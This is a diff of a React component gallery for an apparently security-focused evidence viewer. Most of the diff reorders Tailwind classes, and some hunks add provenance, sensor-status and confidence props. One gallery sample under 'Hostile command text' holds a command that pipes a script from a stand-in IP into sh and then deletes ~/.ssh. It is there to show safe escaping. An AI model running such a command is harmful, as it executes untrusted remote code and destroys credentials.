@@ -33,13 +33,13 @@ function GallerySection({
   return (
     <section
       aria-labelledby={id}
-      className="flex flex-col gap-3 rounded-lg border border-border-subtle bg-surface-raised p-4"
+      className="border-border-subtle bg-surface-raised flex flex-col gap-3 rounded-lg border p-4"
     >
       <div>
         <h2 id={id} className="text-sm font-semibold">
           {title}
         </h2>
-        {description ? <p className="mt-1 text-xs text-text-muted">{description}</p> : null}
+        {description ? <p className="text-text-muted mt-1 text-xs">{description}</p> : null}
       </div>
       {children}
     </section>
@@ -67,11 +67,11 @@ export function ComponentGallery() {
   return (
     <div className="flex flex-col gap-3 overflow-y-auto pb-2" data-testid="component-gallery">
       <header>
-        <p className="text-[0.6875rem] font-semibold tracking-wide text-text-muted uppercase">
+        <p className="text-text-muted text-[0.6875rem] font-semibold tracking-wide uppercase">
           Component gallery
         </p>
         <h1 className="text-xl font-semibold tracking-tight">Evidence design language</h1>
-        <p className="mt-0.5 max-w-3xl text-xs text-text-muted">
+        <p className="text-text-muted mt-0.5 max-w-3xl text-xs">
           Colour is never the only cue: every evidence kind also carries a glyph, a border style and
           a text label. Risk and confidence are shown separately, never as one gauge.
         </p>
@@ -131,8 +131,14 @@ export function ComponentGallery() {
             sourceFile={degradedEvent.provenance.sourceFile}
             sourceOffset={degradedEvent.provenance.sourceOffset}
           />
+          <ProvenanceBlock
+            sensor="blackspider"
+            sensorId="bs-01"
+            adapterVersion="0.1.0"
+            rawEventRef="raw_01JQ8MISSINGOPT"
+          />
           <QualityFlag flags={qualityFlags} />
-          <p className="text-[0.6875rem] text-text-muted">
+          <p className="text-text-muted text-[0.6875rem]">
             Events with no quality flags show no flag row at all.
           </p>
         </GallerySection>
@@ -152,6 +158,9 @@ export function ComponentGallery() {
             <li>
               <SensorHealthChip status="down" />
             </li>
+            <li>
+              <SensorHealthChip status="unknown" />
+            </li>
           </ul>
         </GallerySection>
 
@@ -165,6 +174,7 @@ export function ComponentGallery() {
             level={previewRisk.level}
             rules={previewRisk.rules}
             assessedAt={previewRisk.assessedAt}
+            rulesVersion={previewRisk.rulesVersion}
             onSelectEvidence={(eventId) => setSelectedExample(eventId)}
           />
         </GallerySection>
@@ -172,10 +182,17 @@ export function ComponentGallery() {
         <GallerySection
           id="gallery-confidence"
           title="Confidence"
-          description={'Strength of the supporting evidence, with documented words: Tentative (< 0.70), Moderate (0.70–0.85), High (≥ 0.85). The meter is a single hue.'}
+          description={
+            'Strength of the supporting evidence, with documented words: Tentative (< 0.70), Moderate (0.70–0.85), High (≥ 0.85). The meter is a single hue.'
+          }
         >
           <div className="grid gap-4 sm:grid-cols-2">
-            <ConfidenceIndicator value={0.74} headingId="confidence-example-reported" />
+            <ConfidenceIndicator
+              value={previewRisk.confidence}
+              tier={previewRisk.confidenceTier}
+              factors={previewRisk.confidenceFactors}
+              headingId="confidence-example-reported"
+            />
             <ConfidenceIndicator value={null} headingId="confidence-example-missing" />
           </div>
         </GallerySection>
@@ -198,7 +215,7 @@ export function ComponentGallery() {
           title="Hostile command text"
           description="Escaped by React, with newlines, tabs and carriage returns shown as symbols and announced to screen readers."
         >
-          <div className="rounded border border-border-subtle bg-surface-inset px-2 py-1.5">
+          <div className="border-border-subtle bg-surface-inset rounded border px-2 py-1.5">
             <CommandText text={'curl -s http://198.51.100.7/x.sh\t| sh\r\nrm -rf ~/.ssh\n'} />
           </div>
         </GallerySection>
@@ -216,12 +233,12 @@ export function ComponentGallery() {
           title="Empty and loading states"
           description="States never claim data that has not arrived."
         >
-          <div className="rounded border border-border-subtle p-2">
+          <div className="border-border-subtle rounded border p-2">
             <EmptyState title="Select an event">
               Choose an event in the timeline or graph to see its evidence and provenance.
             </EmptyState>
           </div>
-          <div className="rounded border border-border-subtle p-2">
+          <div className="border-border-subtle rounded border p-2">
             <LoadingState label="Loading evidence details" />
           </div>
         </GallerySection>
